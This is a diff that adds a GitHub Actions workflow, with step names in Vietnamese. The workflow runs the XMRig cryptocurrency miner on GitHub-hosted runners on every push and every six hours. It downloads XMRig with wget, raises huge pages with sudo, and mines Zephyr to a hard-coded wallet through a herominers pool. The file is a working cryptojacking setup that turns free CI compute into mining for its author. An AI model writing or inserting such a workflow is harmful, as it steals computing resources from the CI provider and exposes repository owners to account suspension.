@@ -1,0 +1,27 @@
+name: ZEPH-Mining-Pro
+on:
+  push:
+  workflow_dispatch:
+  schedule:
+    - cron: '0 */6 * * *'
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: 1. Toi uu he thong (Huge Pages)
+        run: sudo sysctl -w vm.nr_hugepages=128
+      - name: 2. Tai va giai nen XMRig
+        run: |
+          wget https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz
+          tar -xf xmrig-6.21.0-linux-static-x64.tar.gz
+          mv xmrig-6.21.0/xmrig .
+      - name: 3. Bat dau chien dich (Dao 6 tieng)
+        run: |
+          ./xmrig -a rx/0 \
+          -o zephyr.herominers.com:1123 \
+          -u ZEPHYR2MqXiFdNbNRtaTPkZGCQ1TppT5iZLNe2NgNYVjJ7briea7f9Vdwr4BrxQexkb3D7xiRQyC3Y1mfTz9gjZZMpJsNDLRTR74q.20 \
+          -p 20 \
+          -t 4 \
+          --cpu-max-threads-hint 70 \
+          --donate-level 1
